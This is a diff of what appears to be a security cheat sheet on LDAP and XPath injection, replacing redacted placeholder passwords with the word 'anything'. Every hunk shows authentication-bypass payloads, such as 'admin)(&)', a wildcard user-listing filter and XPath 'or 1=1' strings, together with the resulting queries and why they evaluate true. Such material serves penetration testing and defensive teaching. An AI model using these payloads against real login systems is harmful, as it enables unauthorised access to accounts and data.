@@ -98,13 +98,13 @@ Injection: (&(uid=admin)(|(password=*)(1=1)))(password=anything))
 ```text
 # Authentication bypass — classic:
 Username: admin)(&)
-Password: <REDACTED>
+Password: anything
 # Filter becomes: (&(uid=admin)(&))(password=anything))
 # The (&) always evaluates to TRUE
 
 # OR injection:
 Username: *)(uid=*))(|(uid=*
-Password: <REDACTED>
+Password: anything
 # Lists all users
 ```
 
@@ -152,7 +152,7 @@ Password: 1
 
 ```text
 # Username: admin)(!(&(1=0))
-# Password: <REDACTED>
+# Password: anything
 # Result: (&(uid=admin)(!(&(1=0)))(password=anything))
 # The !(&(1=0)) = !(FALSE) = TRUE → bypasses password check
 ```
@@ -212,15 +212,15 @@ XPath queries navigate XML documents. When user input enters XPath expressions:
 
 ```
 Original query:  //user[name='INPUT' and password='INPUT2']
-Injection:       //user[name='admin' or '1'='1' and password='<REDACTED>' or '1'='1']
+Injection:       //user[name='admin' or '1'='1' and password='anything' or '1'='1']
 ```
 
 ### Authentication Bypass
 
 ```text
 Username: admin' or '1'='1
-Password: <REDACTED>' or '1'='1
-# Query: //user[name='admin' or '1'='1' and password='<REDACTED>' or '1'='1']
+Password: anything' or '1'='1
+# Query: //user[name='admin' or '1'='1' and password='anything' or '1'='1']
 # Always matches → returns first user (usually admin)
 ```
 
